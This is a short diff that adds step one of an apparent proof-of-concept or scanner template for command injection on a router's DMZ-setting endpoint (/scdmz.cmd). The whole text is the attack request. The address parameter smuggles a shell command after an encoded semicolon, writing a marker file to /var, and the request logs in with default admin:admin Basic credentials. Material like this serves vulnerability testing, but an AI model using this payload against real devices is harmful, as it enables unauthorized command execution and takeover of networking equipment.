@@ -1,0 +1,6 @@
+[Step 1 注入(需设备已有WAN条目)]
+GET /scdmz.cmd?address=192.168.1.99%3Becho%20PWNED_DMZ%20%3E%20/var/pwn_dmz HTTP/1.1
+Host: {{target}}
+Authorization: Basic YWRtaW46YWRtaW4=
+Content-Length: 0
+Connection: close
